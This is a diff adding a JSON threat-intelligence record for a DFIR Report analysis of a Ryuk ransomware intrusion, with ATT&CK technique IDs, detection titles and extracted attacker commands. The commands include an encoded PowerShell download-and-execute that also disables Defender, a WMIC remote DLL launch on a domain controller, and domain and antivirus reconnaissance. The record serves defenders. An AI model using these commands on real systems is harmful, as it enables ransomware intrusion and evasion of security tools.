@@ -1,0 +1,137 @@
+{
+ "id": "2020-10-08-dfir-report-ryuks-return",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Ryuk's Return",
+ "url": "https://thedfirreport.com/2020/10/08/ryuks-return/",
+ "published": "2020-10-08",
+ "summary": "Intro The Ryuk group went from an email to domain wide ransomware in 29 hours and asked for over $6 million to unlock our systems. They used tools such as Cobalt Strike, AdFind, WMI, vsftpd, PowerShell, PowerView, and Rubeus to accomplish their objective. Ryuk has been one of the most proficient ransomware gangs in the […]",
+ "techniques": [
+  "T1018",
+  "T1204",
+  "T1047",
+  "T1035",
+  "T1064",
+  "T1086",
+  "T1085",
+  "T1055",
+  "T1078",
+  "T1089",
+  "T1087",
+  "T1482",
+  "T1046",
+  "T1012",
+  "T1063",
+  "T1021",
+  "T1043",
+  "T1071",
+  "T1486"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "Sigma",
+   "title": "Detects AdFind usage from a past case",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /node:\"DC.example.domain\" process call create \"rundll32 C:\\PerfLogs\\arti64.dll, StartW\"",
+   "program": "wmic.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -exec bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAOgA3ADgAMAAxAC8AJwApADsAIABTAGUAdAAtAE0AcABQAHIAZQBmAGUAcgBlAG4AYwBlACAALQBEAGkAcwBhAGIAbABlAFIAZQBhAGwAdABpAG0AZQBNAG8AbgBpAHQAbwByAGkAbgBnACAAJAB0AHIAdQBlAA==",
+   "program": "powershell.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Day 1"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain admins\" /DOMAIN",
+   "program": "net.exe",
+   "section": "Day 1"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:",
+   "program": "nltest.exe",
+   "section": "Day 2"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-NetComputer -operatingsystem *server*",
+   "section": "Day 2"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /Node:localhost /Namespace:\\\\\\\\root\\\\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List",
+   "program": "wmic.exe",
+   "section": "Day 2"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Import-Module ActiveDirectory; Get-ADComputer -Filter {enabled -eq $true} -properties *|select Name, DNSHostName, OperatingSystem, LastLogonDate | Export-CSV C:\\Users\\AllWindows.csv -NoTypeInformation -Encoding UTF8",
+   "section": "Day 2"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /node:\\\"DC.example.domain\\\" process call create \\\"rundll32 C:\\\\PerfLogs\\\\arti64.dll, StartW\\\"",
+   "program": "wmic.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C dir \\\\Server\\c$",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\taskkill.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\taskmgr.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\wbem\\wmiprvse.exe",
+   "section": "Impact"
+  }
+ ]
+}
